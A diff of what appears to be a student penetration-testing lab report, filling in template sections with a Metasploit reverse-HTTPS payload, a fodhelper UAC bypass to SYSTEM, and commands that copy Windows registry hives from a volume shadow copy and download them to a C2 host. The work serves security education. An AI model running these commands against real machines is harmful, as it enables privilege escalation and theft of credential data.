@@ -23,7 +23,7 @@
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<YOUR_IP> LPORT=<YOUR_PORT> -f exe -o payload.exe
 ```
 
-<img width="418" height="225" alt="image" src="https://github.com/user-attachments/assets/a61fd483-e76e-4e0e-80d0-46952a552701" />
+<img width="508" height="278" alt="image" src="https://github.com/user-attachments/assets/e1dd6e38-1797-455d-8f22-d7af8d356d0a" />
 
 ### 2.2 Listener Configuration
 
@@ -117,6 +117,8 @@ getuid
 | getprivs | `getprivs` | \[FINDING — Windows privileges held by current token\] |
 | ps | `ps` | \[FINDING — running processes; AV/EDR presence, injection targets\] |
 | checkvm | `run post/windows/gather/checkvm` | \[FINDING — confirms target is running in a VM\] |
+| local_exploit_suggester | ' use post/multi/recon/local_exploit_suggester; set SESSION 1; run; | Assist in finding potential exploits |
+
 
 <img width="272" height="51" alt="image" src="https://github.com/user-attachments/assets/1bd080ae-9ca2-4f85-ae45-4db99efbdd19" />
 
@@ -127,6 +129,11 @@ getuid
 <img width="444" height="303" alt="image" src="https://github.com/user-attachments/assets/f9cf6e0c-0b36-46a7-975e-14a2185c58e2" />
 
 <img width="308" height="54" alt="image" src="https://github.com/user-attachments/assets/45e0a5d5-6a64-4405-86c0-d8fbe5024bda" />
+
+<img width="1244" height="639" alt="image" src="https://github.com/user-attachments/assets/33670551-52de-4fff-b7b5-536e0aac124b" />
+
+<img width="1250" height="294" alt="image" src="https://github.com/user-attachments/assets/dd53d601-947f-4b30-b316-2658156e1839" />
+
 
 
 ### 4.2 Custom Enumeration Script
@@ -280,26 +287,42 @@ sudo python3 /tmp/extract_smtp.py
 
 ### 6.1 Vulnerability Identified
 
-**Name / CVE:** \[NAME / CVE-ID\]
+**Name / CVE:** UAC Bypass via Fodhelper; design flaw
 
-**Root Cause:** \[TECHNICAL EXPLANATION — e.g. misconfigured service permission, insecure ACL\]
+**Root Cause:** A lack of registry validation and auth-elevation inheritance within the Windows Feature of fodhelper.exe allows us to bypass UAC through registry hijacking and trusted process spoofing. Being a default administrative binary in Windows and signed by microsoft, it auto elevates without displaying a UAC prompt.
 
-**How It Bypasses Standard Controls:** \[EXPLANATION\]
+**How It Bypasses Standard Controls:** When a user account belonging to the local Administrators group runs under a medium integrity split token, UAC normally restricts privledged actions. By using a custom execution payload into HKCU\Software\Classes\ms-settings\Shell\Open\command and invoking fodhelper.exe, the auto elevating execuatble reads and executes the custom registry value under a High Integrity token, bypassing the UAC interaction prompt.
 
-**Link to Phase 2 Enumeration:** \[WHICH enumeration finding pointed you to this vector\]
+Once a session has been established with the first reverse_https payload, run these commands via msf to exploit the weakness:
+
+```
+use exploit/windows/local/bypassuac_fodhelper
+set SESSION 1
+set PAYLOAD windows/meterpreter/reverse_https
+set LHOST 10.0.17.37
+set LPORT 12003
+exploit
+
+meterpreter > getuid
+meterpreter > getsystem
+meterpreter > getuid
+```
+
+<img width="642" height="376" alt="image" src="https://github.com/user-attachments/assets/a593e63c-3d23-4b06-a5ca-93b6656f7816" />
+
+**Link to Phase 2 Enumeration:** Using getprivs to identify that champuser belongs to the BUILTIN\Administrators group was key. If the account is only an unprivileged user without local admin group membership, the UAC bypass vectors would not work.
 
 ### 6.2 Exploitation
 
-&#91;SCREENSHOT: exploit run / elevation to SYSTEM\]
-
-```
-[COMMAND: getuid showing NT AUTHORITY\SYSTEM]
-```
+<img width="411" height="78" alt="image" src="https://github.com/user-attachments/assets/44d8459f-8a2c-4650-b7d2-585ffe9bc20a" />
 
 ### 6.3 C2-Side Verification (vssadmin)
 
 ```
-[COMMAND: vssadmin list shadows]
+shell
+wmic shadowcopy call create Volume="C:\"
+
+vssadmin list shadows
 ```
 
 &#91;SCREENSHOT: output confirming shadow copy exists via the SYSTEM-level session\]
@@ -308,7 +331,21 @@ sudo python3 /tmp/extract_smtp.py
 
 ## 7. (+3 Extra Credit) Exfiltrate Volume Shadow Copy
 
-&#91;COMMAND(S): transfer of VSC backup to C2\]
+```
+shell
+powershell
+vssadmin list shadows
+mklink /d C:\Users\Public\vsc_mount\ \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\
+Compress-Archive -Path "C:\Users\Public\vsc_mount\Windows\System32\config" -DestinationPath "C:\Users\Public\vsc_backup.zip" -Force
+exit 
+exit
+download "C:\\Users\\Public\\vsc_backup.zip" "~/Downloads/vsc_backup.zip"
+
+# Navigate to Downloads on C2
+
+unzip vsc_backup.zip -d extracted_vsc_restored/
+tree extracted_vsc_restored/
+```
 
 &#91;SCREENSHOT: files restored and verified on C2\]
 
